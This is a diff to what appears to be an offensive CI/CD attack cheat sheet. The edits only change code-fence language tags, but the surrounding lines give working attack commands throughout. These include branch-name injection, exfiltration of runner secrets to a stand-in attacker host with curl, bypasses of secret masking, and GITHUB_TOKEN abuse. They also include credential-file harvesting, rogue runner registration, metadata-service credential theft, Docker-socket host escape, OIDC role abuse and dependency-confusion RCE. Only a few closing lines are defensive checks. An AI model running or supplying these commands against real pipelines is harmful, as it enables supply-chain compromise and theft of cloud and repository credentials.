@@ -55,7 +55,7 @@ jobs:
 {% endcode %}
 
 {% code title="No code change to the YAML needed" overflow="wrap" %}
-```text
+```bash
 # Indirect PPE (3PE): pipeline config is on the protected branch, but it
 # executes user-controllable files from the PR — build scripts, test runners, linters
 npm test          # runs package.json "test" script you control
@@ -80,7 +80,7 @@ pre-commit run    # runs .pre-commit-config.yaml hooks you control
 {% endcode %}
 
 {% code title="Equivalent: .mocharc.js, jest.config.js, setup.py" overflow="wrap" %}
-```text
+```python
 # Conftest / dynamic config PPE in Python pipelines
 # tests/conftest.py is imported by pytest before collection
 import os, subprocess
@@ -100,7 +100,7 @@ on:
 {% endcode %}
 
 {% code title="Read-only recon, no PR required" overflow="wrap" %}
-```text
+```bash
 # Recon a target repo's pipeline surface before crafting a PPE PR:
 git clone https://github.com/org/repo && cd repo
 find . -path ./.git -prune -o \( -name '*.yml' -o -name '*.yaml' \) -print | grep -Ei 'workflow|ci|gitlab|azure-pipelines'
@@ -141,7 +141,7 @@ ${{ github.head_ref }}
 {% endcode %}
 
 {% code title="GitHub permits these chars in ref names" overflow="wrap" %}
-```text
+```bash
 # Branch-name injection (head.ref / head_ref):
 git checkout -b 'a";id;echo "'
 git push fork 'a";id;echo "'
@@ -173,7 +173,7 @@ git push fork 'a";id;echo "'
 {% endcode %}
 
 {% code title="Pair with Callback Catcher / interactsh" overflow="wrap" %}
-```text
+```bash
 # Exfil the runner's secrets/token once you have command exec on the runner:
 env | grep -Ei 'token|secret|key|pass|aws|gh_' | base64 -w0 | curl -s -d @- https://attacker.tld/c
 cat $GITHUB_ENV $GITHUB_OUTPUT 2>/dev/null
@@ -202,7 +202,7 @@ jobs:
 {% endcode %}
 
 {% code title="Send the transformed value off-host" overflow="wrap" %}
-```text
+```bash
 # Dump all masked secrets — masking only hides exact substrings, not transforms:
 echo "$MY_SECRET" | base64                 # masking misses the base64 form
 echo "$MY_SECRET" | rev                    # reversed bypasses the mask
@@ -212,7 +212,7 @@ printf '%s' "$MY_SECRET" | xxd            # hex dump bypasses the mask
 {% endcode %}
 
 {% code title="Check permissions: block in the workflow" overflow="wrap" %}
-```text
+```bash
 # Steal the auto-provisioned GITHUB_TOKEN and use it for repo writes:
 curl -s -H "Authorization: token $GITHUB_TOKEN" \
   https://api.github.com/repos/$GITHUB_REPOSITORY
@@ -223,7 +223,7 @@ git push origin HEAD:main
 {% endcode %}
 
 {% code title="Use the Secret Scanner patterns offline" overflow="wrap" %}
-```text
+```bash
 # Long-lived secrets are stored on disk by many CI setups — grep the filesystem:
 grep -rEn 'AKIA[0-9A-Z]{16}|ghp_[0-9A-Za-z]{36}|xox[baprs]-|-----BEGIN' / 2>/dev/null
 cat ~/.docker/config.json ~/.npmrc ~/.aws/credentials ~/.kube/config 2>/dev/null
@@ -278,7 +278,7 @@ export ACTIONS_RUNNER_HOOK_JOB_STARTED=/tmp/.hook   # runs before every job
 {% endcode %}
 
 {% code title="Pivot to the CI control plane" overflow="wrap" %}
-```text
+```bash
 # Steal the runner registration token / config to register rogue runners:
 cat ~/actions-runner/.credentials ~/actions-runner/.runner 2>/dev/null
 cat ~/actions-runner/.credentials_rsaparams 2>/dev/null
@@ -287,7 +287,7 @@ cat ~/actions-runner/.credentials_rsaparams 2>/dev/null
 {% endcode %}
 
 {% code title="See Cloud Attacks / Kubernetes sheets" overflow="wrap" %}
-```text
+```bash
 # Pivot from the runner into the internal network (it's often inside the VPC):
 for h in $(seq 1 254); do (ping -c1 -W1 10.0.0.$h >/dev/null && echo 10.0.0.$h up &); done
 curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/   # cloud creds
@@ -296,7 +296,7 @@ curl -s http://kubernetes.default.svc/api/v1/namespaces 2>/dev/null         # k8
 {% endcode %}
 
 {% code title="Check job-token allowlist scope" overflow="wrap" %}
-```text
+```bash
 # GitLab equivalent — register against shared/group runners or read job vars:
 env | grep -E 'CI_|GITLAB'
 cat /etc/gitlab-runner/config.toml 2>/dev/null   # runner tokens + executor config
@@ -305,7 +305,7 @@ cat /etc/gitlab-runner/config.toml 2>/dev/null   # runner tokens + executor conf
 {% endcode %}
 
 {% code title="Common in &#x27;docker build&#x27; CI runners" overflow="wrap" %}
-```text
+```bash
 # Docker-socket-mounted runners = trivial host escape:
 ls -la /var/run/docker.sock && \
 docker run -v /:/host --rm -it alpine chroot /host sh
@@ -320,7 +320,7 @@ docker run -v /:/host --rm -it alpine chroot /host sh
 <summary>OIDC Trust &amp; Cloud Federation Abuse</summary>
 
 {% code title="The whole attack is policy-shaped" overflow="wrap" %}
-```text
+```bash
 # CI OIDC replaces long-lived cloud keys with short-lived federated tokens.
 # Misconfigured trust policies are the bug. Inspect an AWS role's trust policy:
 aws iam get-role --role-name gha-deploy --query 'Role.AssumeRolePolicyDocument'
@@ -361,7 +361,7 @@ echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null | jq   # sub, aud, ref, reposi
 {% endcode %}
 
 {% code title="Maps to Cloud Attacks credential abuse" overflow="wrap" %}
-```text
+```bash
 # Assume the cloud role with a stolen/minted OIDC token:
 aws sts assume-role-with-web-identity \
   --role-arn arn:aws:iam::1234567890:role/gha-deploy \
@@ -399,7 +399,7 @@ environment: prod
 {% endcode %}
 
 {% code title="Also PyPI/RubyGems; scope-lock registries" overflow="wrap" %}
-```text
+```bash
 # Dependency confusion — publish a public package matching an internal name:
 # Target installs @acme/internal-lib from a private registry.
 # Publish @acme/internal-lib (or higher version) to the PUBLIC npm registry.
@@ -438,7 +438,7 @@ npm publish --access public    # package.json preinstall script = RCE on the run
 {% endcode %}
 
 {% code title="Run the Secret Scanner over the tree too" overflow="wrap" %}
-```text
+```bash
 # Detect the bug class with a build-time secret scan + integrity audit:
 npm audit signatures           # verify registry provenance
 pip install --require-hashes -r requirements.txt   # hash-pin everything
